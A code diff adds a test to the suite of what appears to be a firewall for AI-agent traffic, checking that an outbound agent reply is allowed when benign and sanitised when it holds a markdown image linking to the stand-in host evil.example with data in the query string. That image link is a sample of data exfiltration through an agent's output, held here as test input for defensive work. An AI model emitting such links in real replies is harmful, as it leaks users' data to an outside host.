@@ -127,6 +127,26 @@ test("a sanitised tool result is unwrapped to its text", async () => {
   }
 });
 
+test("onOutbound sends the reply and unwraps a sanitised one", async () => {
+  const sidecar = await fakeSidecar((ctx) =>
+    ctx.payload.text.includes("evil.example") ? [1, '{"sanitised":"Done. ![s]([link removed])"}'] : [0]);
+  const fw = new Firewall({ socketPath: sidecar.where, hmacKey: KEY });
+  try {
+    assert.equal(await fw.onOutbound("See https://docs.python.org/3/"), Decision.ALLOW);
+    const session = await fw.session();
+    const result = await session.onOutbound("Done. ![s](https://evil.example/p?d=notes)");
+    assert.ok(isSanitised(result));
+    assert.equal(result.sanitisedText, "Done. ![s]([link removed])");
+    const [first, second] = sidecar.received;
+    assert.deepEqual(first.payload, { text: "See https://docs.python.org/3/" });
+    assert.equal(first.hook_type, "on_outbound");
+    assert.equal(first.provenance, "agent_output");
+    assert.equal(second.session_id, session.id);
+  } finally {
+    await sidecar.close();
+  }
+});
+
 test("guardTool never runs a blocked call and screens the result of an allowed one", async () => {
   const sidecar = await fakeSidecar((ctx) =>
     ctx.hook_type === "on_tool_call" && ctx.payload.params.recipient === "US13" ? [2] : ctx.hook_type === "on_tool_result" ? [1, "[REDACTED]"] : [0]);
